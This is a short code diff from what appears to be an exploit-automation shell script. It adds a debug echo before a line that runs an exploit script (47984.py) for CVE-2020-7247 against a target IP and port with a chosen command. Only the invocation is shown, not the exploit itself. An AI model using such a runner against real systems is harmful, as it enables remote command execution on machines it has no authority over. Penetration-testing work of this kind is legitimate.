@@ -481,6 +481,7 @@ perform_cve_2020_7247_alt() {
         cmd=$(echo $cmd | sed -E "s/'/\"/g")
         echo "cmd is not set, using default: $cmd"
     fi
+    echo python 47984.py $target_ip $target_port "$cmd"
     python 47984.py $target_ip $target_port "$cmd"
     popd || exit 1    
 }
